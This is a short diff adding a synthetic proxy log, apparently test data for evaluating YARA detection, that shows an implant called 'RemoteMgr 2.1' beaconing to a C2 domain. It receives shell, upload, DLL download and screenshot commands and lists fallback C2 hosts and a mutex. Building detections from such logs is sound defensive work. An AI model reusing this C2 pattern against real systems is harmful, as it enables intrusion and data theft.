@@ -1,0 +1,15 @@
+Proxy / network log extract (synthetic sample for SmartYARA evaluation)
+Host: WIN-7Q2ME (10.0.12.44)
+
+2026-11-30 08:00:01 POST http://cdn-sync-check.top/gate.php  ua="Mozilla/4.0 (compatible; RemoteMgr 2.1)"
+    body: id=WIN-7Q2ME&os=10.0.19045&av=Defender&ver=2.1
+2026-11-30 08:00:01 200 response: {"cmd":"sleep","interval":60}
+2026-11-30 08:01:02 POST http://cdn-sync-check.top/gate.php  (beacon, jitter 12%)
+2026-11-30 08:05:07 response: {"cmd":"shell","arg":"whoami /all"}
+2026-11-30 08:05:09 POST http://cdn-sync-check.top/upload.php  file=result.txt
+2026-11-30 08:20:44 response: {"cmd":"download","url":"http://203.0.113.91/tools/scr.dll"}
+2026-11-30 08:20:45 GET http://203.0.113.91/tools/scr.dll
+2026-11-30 08:21:10 response: {"cmd":"screenshot"}
+Fallback C2 list from config: cdn-sync-check.top, 203.0.113.91:8080, 198.51.100.47:443
+Mutex: Global\RMgr_7f3a91c2
+InternetOpenA("RemoteMgr 2.1") InternetConnectA HttpSendRequestA
